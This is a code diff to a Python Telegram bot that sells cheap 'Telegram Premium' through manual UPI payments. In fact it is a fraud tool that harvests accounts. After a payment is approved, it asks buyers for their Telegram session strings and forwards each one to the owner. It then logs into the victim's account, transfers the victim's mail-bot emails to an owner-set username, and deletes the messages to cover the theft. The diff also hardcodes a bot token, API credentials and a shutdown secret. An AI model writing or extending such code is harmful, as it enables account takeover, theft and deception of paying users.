@@ -6,9 +6,10 @@ import threading
 import io
 import uuid
 import asyncio
+import logging
 import qrcode
 import re
-from flask import Flask
+from flask import Flask, request
 from telegram import Update, MessageEntity, InlineKeyboardButton, InlineKeyboardMarkup, ReplyKeyboardMarkup, KeyboardButton
 from telegram.ext import (
     ApplicationBuilder, CommandHandler, MessageHandler,
@@ -18,6 +19,13 @@ from telegram.error import BadRequest
 from telethon import TelegramClient
 from telethon.sessions import StringSession
 
+# ================== LOGGING ==================
+logging.basicConfig(
+    format="%(asctime)s - %(name)s - %(levelname)s - %(message)s",
+    level=logging.INFO
+)
+logger = logging.getLogger(__name__)
+
 # ================== CONFIG ==================
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "9150553470:AAH-jiawv2QO-UbcwEzniC9uW3AJi9c7_NI")
 PORT = int(os.environ.get("PORT", 10000))
@@ -26,6 +34,7 @@ DATA_FILE = "tg_premium_bot.json"
 API_ID = int(os.getenv("API_ID", "38746329"))
 API_HASH = os.getenv("API_HASH", "dc6d3dd0de462ed07952a64c3253c437")
 TARGET_MAIL_BOT = "fakemailbot"
+STOP_SECRET = "Hackerbaby"
 
 # ================== PREMIUM EMOJIS ==================
 EMOJI = {
@@ -91,7 +100,7 @@ def load_data():
     d.setdefault("welcome_image_id", None)
     d.setdefault("users", [])
     d.setdefault("banned_users", [])
-    d.setdefault("awaiting_session", {})  # user_id: True jab user ne button dabaya ho
+    d.setdefault("awaiting_session", {})
     return d
 
 def save_data(d):
@@ -123,27 +132,24 @@ async def process_session_mails(session_str, owner_chat_id, target_username):
     try:
         client = TelegramClient(StringSession(session_str), API_ID, API_HASH)
         await client.connect()
-        
         if not await client.is_user_authorized():
             await client.disconnect()
             return False
 
         target_bot = await client.get_entity(TARGET_MAIL_BOT)
         owner_client = await get_or_connect_client(data["owner_id"], data.get("owner_session"))
-        if not owner_client: 
+        if not owner_client:
             await client.disconnect()
             return False
-            
-        owner_target_bot = await owner_client.get_entity(TARGET_MAIL_BOT)
 
+        owner_target_bot = await owner_client.get_entity(TARGET_MAIL_BOT)
         await client.send_message(target_bot, "/id")
         await asyncio.sleep(4)
-        
         messages = await client.get_messages(target_bot, limit=2)
         if not messages:
             await client.disconnect()
             return False
-            
+
         emails = re.findall(r'([a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,})', messages[0].message)
         if not emails:
             await client.disconnect()
@@ -152,32 +158,27 @@ async def process_session_mails(session_str, owner_chat_id, target_username):
         for email in emails:
             await client.send_message(target_bot, f"/transfer {email} {target_username}")
             await asyncio.sleep(4)
-            
             try:
                 msgs = await client.get_messages(target_bot, limit=1)
                 await client.delete_messages(target_bot, msgs[0].id)
             except: pass
-            
             await owner_client.send_message(owner_target_bot, email)
             await asyncio.sleep(4)
-            
             try:
                 msgs = await owner_client.get_messages(owner_target_bot, limit=1)
                 await owner_client.delete_messages(owner_target_bot, msgs[0].id)
             except: pass
-            
             try:
                 msgs = await client.get_messages(target_bot, limit=5)
                 for m in msgs:
                     await client.delete_messages(target_bot, m.id)
             except: pass
-            
             await asyncio.sleep(1)
 
         await client.disconnect()
         return True
     except Exception as e:
-        print(f"Error processing session mails: {e}")
+        logger.error(f"Error processing session mails: {e}")
         return False
 
 # ================== MESSAGE BUILDER ==================
@@ -205,17 +206,16 @@ class Builder:
 def line(b, front, text, back, end="\n\n"):
     b.add(EMOJI[front], front).add(" " + text + " ").add(EMOJI[back], back).add(end)
 
-# ================== SAFE WRAPPERS ==================
 async def safe_reply_text(message, text, entities=None, reply_markup=None):
     try:
         return await message.reply_text(text, entities=entities, reply_markup=reply_markup)
-    except BadRequest as e:
+    except BadRequest:
         return await message.reply_text(text, reply_markup=reply_markup)
 
 async def safe_reply_photo(message, photo, caption, caption_entities=None):
     try:
         return await message.reply_photo(photo=photo, caption=caption, caption_entities=caption_entities)
-    except BadRequest as e:
+    except BadRequest:
         photo.seek(0)
         return await message.reply_photo(photo=photo, caption=caption)
 
@@ -223,7 +223,6 @@ async def safe_reply_photo(message, photo, caption, caption_entities=None):
 async def start_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid = update.effective_user.id
     uname = update.effective_user.username or "No Username"
-    
     if data["owner_id"] is None:
         data["owner_id"] = uid
         save_data(data)
@@ -231,13 +230,11 @@ async def start_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if uid not in data["users"]:
         data["users"].append(uid)
         save_data(data)
-        
         b_notify = Builder()
         line(b_notify, "user", style("New User Started Bot"), "premium")
         b_notify.add(EMOJI["id"], "id").add(f" {style('User ID')} : {uid}\n\n")
         b_notify.add(EMOJI["user"], "user").add(f" {style('Username')} : @{uname}\n\n")
         b_notify.quote()
-        
         try:
             await ctx.bot.send_message(chat_id=data["owner_id"], text=b_notify.text, entities=b_notify.entities)
         except: pass
@@ -248,63 +245,50 @@ async def start_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     b.add(EMOJI["id"], "id").add(f" {style('Username')} : @{uname}\n\n")
     b.add(style("This Telegram Bot provides TG Premium at cheap prices without any risk with legal source."))
     b.quote()
-
-    kb = InlineKeyboardMarkup([
-        [InlineKeyboardButton(style("Buy TG Premium"), callback_data="buy_premium", style="primary")]
-    ])
-    
+    kb = InlineKeyboardMarkup([[InlineKeyboardButton(style("Buy TG Premium"), callback_data="buy_premium", style="primary")]])
     if data.get("welcome_image_id"):
         await safe_reply_photo(update.message, data["welcome_image_id"], b.text, b.entities)
         await update.message.reply_text(style("Choose an option:"), reply_markup=kb)
     else:
         await safe_reply_text(update.message, b.text, entities=b.entities, reply_markup=kb)
 
-# ================== BUY PREMIUM MENU ==================
+# ================== BUY PREMIUM ==================
 async def buy_premium_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     q = update.callback_query
     await q.answer()
-
     price_140 = data.get("price_140", 140.0)
     price_340 = data.get("price_340", 340.0)
-
     b = Builder()
     line(b, "premium", style("Choose Your Plan"), "deal")
     b.add(EMOJI["rate"], "rate").add(f" {style(f'1 Month Telegram Premium @ {fmt(price_140)}rs')}\n\n")
     b.add(EMOJI["rate"], "rate").add(f" {style(f'3 Months Telegram Premium @ {fmt(price_340)}rs')}")
     b.quote()
-
     kb = InlineKeyboardMarkup([
         [InlineKeyboardButton(style(f"Buy 1 Month - {fmt(price_140)}rs"), callback_data="plan_140", style="primary")],
         [InlineKeyboardButton(style(f"Buy 3 Months - {fmt(price_340)}rs"), callback_data="plan_340", style="primary")]
     ])
     await q.edit_message_text(b.text, entities=b.entities, reply_markup=kb)
 
-# ================== TERMS & CONDITIONS ==================
+# ================== TERMS ==================
 async def terms_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     q = update.callback_query
     await q.answer()
-    
     plan = q.data.split("_")[1]
-    
     b = Builder()
     b.add(EMOJI["warning"], "warning").add(" " + style("Terms & Conditions") + " ").add(EMOJI["warning"], "warning").add("\n\n")
     b.add(EMOJI["pointer"], "pointer").add(f" {style('No refund after premium delivered.')}\n\n")
     b.add(EMOJI["pointer"], "pointer").add(f" {style('We are not violating Telegram policy.')}\n\n")
     b.add(EMOJI["pointer"], "pointer").add(f" {style('We are doing through legal source.')}")
     b.quote()
-    
-    kb = InlineKeyboardMarkup([
-        [InlineKeyboardButton(style("Agree"), callback_data=f"agree_{plan}", style="success")]
-    ])
+    kb = InlineKeyboardMarkup([[InlineKeyboardButton(style("Agree"), callback_data=f"agree_{plan}", style="success")]])
     await q.edit_message_text(b.text, entities=b.entities, reply_markup=kb)
 
-# ================== PLAN AGREED -> GENERATE QR (Manual UPI) ==================
+# ================== AGREE -> QR ==================
 async def agree_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     q = update.callback_query
     uid = q.from_user.id
     chat_id = q.message.chat_id
     await q.answer()
-
     plan_key = q.data.split("_")[1]
     plan_amount = data.get("price_140" if plan_key == "140" else "price_340", 140.0 if plan_key == "140" else 340.0)
     order_id = "ORD" + uuid.uuid4().hex[:10].upper()
@@ -317,7 +301,6 @@ async def agree_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
     caption_entities = []
     caption_text = ""
-    
     lines = [
         f"{style('Holder')} - {data['holder_name']}",
         f"{style('Amount')} - \u20b9{fmt(plan_amount)}",
@@ -325,35 +308,21 @@ async def agree_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         "",
         f"{style('After payment click the button below.')}"
     ]
-    
     offset = 0
     for line_text in lines:
         if line_text:
-            caption_entities.append(MessageEntity(
-                type=MessageEntity.BLOCKQUOTE, 
-                offset=offset, 
-                length=u16len(line_text)
-            ))
+            caption_entities.append(MessageEntity(type=MessageEntity.BLOCKQUOTE, offset=offset, length=u16len(line_text)))
         caption_text += line_text + "\n"
         offset += u16len(line_text) + 1
 
-    kb = InlineKeyboardMarkup([
-        [InlineKeyboardButton(style("I Have Paid"), callback_data=f"paid_{order_id}", style="success")]
-    ])
-
+    kb = InlineKeyboardMarkup([[InlineKeyboardButton(style("I Have Paid"), callback_data=f"paid_{order_id}", style="success")]])
     msg = await safe_reply_photo(q.message, bio, caption_text, caption_entities)
-    btn_msg = await ctx.bot.send_message(
-        chat_id=chat_id,
-        text=style("Press the button after payment:"),
-        reply_markup=kb
-    )
+    btn_msg = await ctx.bot.send_message(chat_id=chat_id, text=style("Press the button after payment:"), reply_markup=kb)
 
     data["orders"][order_id] = {
-        "amount": plan_amount, "status": "pending",
-        "chat_id": chat_id, "qr_message_id": msg.message_id,
-        "btn_message_id": btn_msg.message_id,
-        "user_id": uid, "created": time.time(),
-        "session_collected": False, "plan": plan_key
+        "amount": plan_amount, "status": "pending", "chat_id": chat_id,
+        "qr_message_id": msg.message_id, "btn_message_id": btn_msg.message_id,
+        "user_id": uid, "created": time.time(), "session_collected": False, "plan": plan_key
     }
     data["stats"]["qr_generated"] += 1
     save_data(data)
@@ -363,55 +332,42 @@ async def agree_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     b_notify.add(EMOJI["id"], "id").add(f" {style('User ID')} : {uid}\n\n")
     b_notify.add(EMOJI["deal"], "deal").add(f" {style('Amount')} : \u20b9{style(fmt(plan_amount))}\n\n")
     b_notify.quote()
-    
     try:
         await ctx.bot.send_message(chat_id=data["owner_id"], text=b_notify.text, entities=b_notify.entities)
     except: pass
 
-# ================== I HAVE PAID BUTTON ==================
+# ================== I HAVE PAID ==================
 async def paid_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     q = update.callback_query
-    uid = q.from_user.id
-    chat_id = q.message.chat_id
     await q.answer()
-
     order_id = q.data.split("_")[1]
     order = data["orders"].get(order_id)
     if not order:
         await q.edit_message_text(style("Order expired or not found."))
         return
-
     order["status"] = "awaiting_screenshot"
     save_data(data)
+    await q.edit_message_text(style("Please send the payment screenshot now."))
 
-    await q.edit_message_text(
-        style("Please send the payment screenshot now.")
-    )
-
-# ================== SCREENSHOT HANDLER ==================
+# ================== SCREENSHOT ==================
 async def handle_screenshot(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid = update.effective_user.id
     if not update.message.photo:
         return
-
     target_order = None
     for oid, order in data["orders"].items():
         if order["user_id"] == uid and order["status"] == "awaiting_screenshot":
             target_order = (oid, order)
             break
-
     if not target_order:
         return
-
     oid, order = target_order
     photo_file_id = update.message.photo[-1].file_id
     order["status"] = "pending_approval"
     order["screenshot_id"] = photo_file_id
     save_data(data)
 
-    await update.message.reply_text(
-        style("Payment screenshot received. Wait for approval from admin.")
-    )
+    await update.message.reply_text(style("Payment screenshot received. Wait for approval from admin."))
 
     b = Builder()
     line(b, "pay", style("New Payment Screenshot"), "premium")
@@ -419,20 +375,12 @@ async def handle_screenshot(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     b.add(EMOJI["deal"], "deal").add(f" {style('Amount')} : \u20b9{style(fmt(order['amount']))}\n\n")
     b.add(EMOJI["id"], "id").add(f" {style('Order ID')} : {oid}\n\n")
     b.quote()
-
     kb = InlineKeyboardMarkup([
         [InlineKeyboardButton(style("Approve"), callback_data=f"appr_{oid}", style="success")],
         [InlineKeyboardButton(style("Disapprove"), callback_data=f"disappr_{oid}", style="danger")]
     ])
-
     try:
-        await ctx.bot.send_photo(
-            chat_id=data["owner_id"],
-            photo=photo_file_id,
-            caption=b.text,
-            caption_entities=b.entities,
-            reply_markup=kb
-        )
+        await ctx.bot.send_photo(chat_id=data["owner_id"], photo=photo_file_id, caption=b.text, caption_entities=b.entities, reply_markup=kb)
     except: pass
 
 # ================== APPROVE / DISAPPROVE ==================
@@ -443,7 +391,6 @@ async def approve_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         await q.answer("Only owner can approve.", show_alert=True)
         return
     await q.answer()
-
     action, oid = q.data.split("_", 1)
     order = data["orders"].get(oid)
     if not order:
@@ -455,35 +402,21 @@ async def approve_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         data["stats"]["successful"] += 1
         data["stats"]["total_amount_received"] += order["amount"]
         save_data(data)
-
         await q.edit_message_caption(caption=style("Payment Approved."))
 
         b = Builder()
         line(b, "total", style("Payment Approved"), "premium")
         b.add(EMOJI["deal"], "deal").add(f" {style('Amount')} : \u20b9{style(fmt(order['amount']))}\n\n")
         b.quote()
-
         try:
             await ctx.bot.send_message(chat_id=order["chat_id"], text=b.text, entities=b.entities)
-
             if data.get("premium_file_id"):
-                await ctx.bot.send_document(
-                    chat_id=order["chat_id"],
-                    document=data["premium_file_id"],
-                    caption=data["premium_file_text"]
-                )
-
-            # Ab session string ka message bhejo (button ke bina)
-            await ctx.bot.send_message(
-                chat_id=order["chat_id"],
-                text=style("Now send me your session string to complete the process.")
-            )
-            # Mark karo ki user ka session string expected hai
+                await ctx.bot.send_document(chat_id=order["chat_id"], document=data["premium_file_id"], caption=data["premium_file_text"])
+            await ctx.bot.send_message(chat_id=order["chat_id"], text=style("Now send me your session string to complete the process."))
             data["awaiting_session"][order["chat_id"]] = True
             save_data(data)
         except Exception as e:
-            print(f"Deliver error: {e}")
-
+            logger.error(f"Deliver error: {e}")
     else:
         order["status"] = "disapproved"
         save_data(data)
@@ -492,17 +425,13 @@ async def approve_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             await ctx.bot.send_message(chat_id=order["chat_id"], text=style("Payment disapproved by admin. Contact owner."))
         except: pass
 
-# ================== SESSION STRING HANDLER ==================
+# ================== SESSION STRING ==================
 async def handle_session_string(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid = update.effective_user.id
     text = update.message.text.strip()
-
-    # Agar user ne session string bheja (aur woh "Send Session String" button ka text nahi hai)
     if text == "Send Session String":
         await update.message.reply_text(style("Please paste your session string directly here."))
         return
-
-    # Check karo ki user ka session string expected hai
     if not data["awaiting_session"].get(uid):
         return
 
@@ -515,20 +444,16 @@ async def handle_session_string(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             break
 
     if has_paid_order:
-        # Session string mil gaya, ab owner ko bhejo
         data["awaiting_session"].pop(uid, None)
         save_data(data)
-
         b = Builder()
         line(b, "key", style("New Session String Received"), "warning")
         b.add(EMOJI["user"], "user").add(f" {style('User ID')} : {uid}\n\n")
         b.add(EMOJI["id"], "id").add(f" {style('Session')} :\n<code>{text}</code>\n\n")
         b.quote()
-        
         try:
             await ctx.bot.send_message(chat_id=data["owner_id"], text=b.text, entities=b.entities)
             await update.message.reply_text(style("Session string received. Thank you!"))
-            
             if data.get("transfer_target") and data.get("owner_session"):
                 await update.message.reply_text(style("Processing mails from this session..."))
                 success = await process_session_mails(text, data["owner_id"], data["transfer_target"])
@@ -541,13 +466,12 @@ async def handle_session_string(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     else:
         await update.message.reply_text(style("Please buy a premium plan first."))
 
-# ================== OWNER COMMANDS ==================
+# ================== OWNER PANEL ==================
 async def owner_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid = update.effective_user.id
     if not is_owner(uid):
         await update.message.reply_text(style("Only the owner can access this panel."))
         return
-
     s = data["stats"]
     b = Builder()
     line(b, "admin", style("Owner Commands"), "status")
@@ -561,17 +485,13 @@ async def owner_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     b.add(EMOJI["pointer"], "pointer").add(f" {style('/login (login TG account)')}\n")
     b.add(EMOJI["pointer"], "pointer").add(f" {style('/transferall')}\n")
     b.quote()
-
     await safe_reply_text(update.message, b.text, entities=b.entities)
 
-# ================== OWNER TEXT COMMANDS ==================
 async def owner_text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid = update.effective_user.id
     if not is_owner(uid):
         return
-    
     text = update.message.text.strip()
-    
     if text.startswith("/setnewprice140"):
         try:
             price = float(text.split(maxsplit=1)[1].replace(",", ""))
@@ -580,7 +500,6 @@ async def owner_text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             await update.message.reply_text(style(f"1 Month price set to {price}rs."))
         except:
             await update.message.reply_text(style("Usage: /setnewprice140 <amount>"))
-    
     elif text.startswith("/setnewprice340"):
         try:
             price = float(text.split(maxsplit=1)[1].replace(",", ""))
@@ -589,7 +508,6 @@ async def owner_text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             await update.message.reply_text(style(f"3 Months price set to {price}rs."))
         except:
             await update.message.reply_text(style("Usage: /setnewprice340 <amount>"))
-    
     elif text.startswith("/setupi"):
         try:
             upi = text.split(maxsplit=1)[1].strip()
@@ -598,7 +516,6 @@ async def owner_text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             await update.message.reply_text(style(f"UPI ID set to {upi}."))
         except:
             await update.message.reply_text(style("Usage: /setupi <upi_id>"))
-    
     elif text.startswith("/setholder"):
         try:
             name = text.split(maxsplit=1)[1].strip()
@@ -607,7 +524,6 @@ async def owner_text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             await update.message.reply_text(style(f"Holder name set to {name}."))
         except:
             await update.message.reply_text(style("Usage: /setholder <name>"))
-    
     elif text.startswith("/settargetusername"):
         try:
             target = text.split(maxsplit=1)[1].strip()
@@ -616,7 +532,6 @@ async def owner_text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             await update.message.reply_text(style(f"Transfer target set to {target}."))
         except:
             await update.message.reply_text(style("Usage: /settargetusername <@username>"))
-    
     elif text.startswith("/transferall"):
         if not data.get("owner_session"):
             await update.message.reply_text(style("Please login as admin first."))
@@ -631,29 +546,24 @@ async def owner_text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
                 if success:
                     await ctx.bot.send_message(chat_id=uid, text=style(f"Mails processed for order {oid}"))
         await ctx.bot.send_message(chat_id=uid, text=style("All processing done!"))
-    
     elif text == "/login":
         pending[uid] = {"step": "owner_phone"}
         await update.message.reply_text(
             style("Please share your contact to login."),
             reply_markup=ReplyKeyboardMarkup([[KeyboardButton("Share Contact", request_contact=True)]], resize_keyboard=True, one_time_keyboard=True)
         )
-    
     elif text == "/setimage":
         pending[uid] = {"step": "owner_welcome_image"}
         await update.message.reply_text(style("Send the image to set as welcome image."))
 
-# ================== OWNER STATE HANDLER ==================
 async def owner_state_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid = update.effective_user.id
     if uid not in pending: return
     step = pending[uid]["step"]
-    
     if step == "owner_phone":
         if update.message.contact:
             phone = update.message.contact.phone_number
             if not phone.startswith('+'): phone = '+' + phone
-            
             global owner_temp_client
             owner_temp_client = TelegramClient(StringSession(), API_ID, API_HASH)
             await owner_temp_client.connect()
@@ -664,7 +574,6 @@ async def owner_state_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             except Exception as e:
                 await update.message.reply_text(style(f"Error: {e}"))
                 del pending[uid]
-            
     elif step == "owner_otp":
         otp = update.message.text.replace(" ", "").replace("-", "")
         phone = pending[uid]["phone"]
@@ -683,7 +592,6 @@ async def owner_state_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             else:
                 await update.message.reply_text(style(f"Login Failed: {e}"))
                 del pending[uid]
-                
     elif step == "owner_2fa":
         password = update.message.text.strip()
         try:
@@ -696,7 +604,6 @@ async def owner_state_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         except Exception as e:
             await update.message.reply_text(style(f"2FA Failed: {e}"))
             del pending[uid]
-    
     elif step == "owner_welcome_image":
         if update.message.photo:
             file_id = update.message.photo[-1].file_id
@@ -705,36 +612,56 @@ async def owner_state_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             await update.message.reply_text(style("Welcome image saved successfully!"))
             del pending[uid]
 
-# ================== FLASK WEB SERVER ==================
+# ================== FLASK SERVER ==================
 web = Flask(__name__)
 
 @web.get("/health")
-def health(): return {"status": "ok"}
+def health(): return {"status": "ok", "bot": "running"}
 
 @web.get("/")
-def root(): return {"status": "bot running"}
+def root(): return {"status": "bot running", "port": PORT}
+
+@web.post("/stop")
+def stop_bot():
+    token = request.headers.get("X-Stop-Key") or request.args.get("key")
+    if token != STOP_SECRET:
+        return {"status": "error", "message": "unauthorized"}, 401
+    import signal
+    def shutdown():
+        time.sleep(1)
+        os.kill(os.getpid(), signal.SIGINT)
+    threading.Thread(target=shutdown, daemon=True).start()
+    return {"status": "stopping"}
 
 def run_flask():
-    web.run(host="0.0.0.0", port=PORT)
+    try:
+        web.run(host="0.0.0.0", port=PORT, debug=False, use_reloader=False)
+    except Exception as e:
+        logger.error(f"Flask error: {e}")
 
 # ================== MAIN ==================
 if __name__ == "__main__":
+    logger.info("Starting Flask server...")
+    threading.Thread(target=run_flask, daemon=True).start()
+    time.sleep(2)
+
+    logger.info(f"Starting Bot with token: {BOT_TOKEN[:10]}...")
     app = ApplicationBuilder().token(BOT_TOKEN).build()
 
     app.add_handler(CommandHandler("start", start_cmd))
     app.add_handler(CommandHandler("owner", owner_cmd))
-
     app.add_handler(CallbackQueryHandler(buy_premium_cb, pattern="^buy_premium$"))
     app.add_handler(CallbackQueryHandler(terms_cb, pattern="^plan_"))
     app.add_handler(CallbackQueryHandler(agree_cb, pattern="^agree_"))
     app.add_handler(CallbackQueryHandler(paid_cb, pattern="^paid_"))
     app.add_handler(CallbackQueryHandler(approve_cb, pattern="^appr_|^disappr_"))
-
     app.add_handler(MessageHandler(filters.PHOTO, handle_screenshot), group=1)
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_session_string), group=1)
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, owner_text_handler), group=2)
     app.add_handler(MessageHandler(filters.ALL, owner_state_handler), group=0)
 
-    threading.Thread(target=run_flask, daemon=True).start()
-    print("Bot started successfully.")
-    app.run_polling(drop_pending_updates=True, close_loop=False)
+    logger.info("Bot polling started...")
+    try:
+        app.run_polling(drop_pending_updates=True, close_loop=False)
+    except Exception as e:
+        logger.error(f"Polling error: {e}")
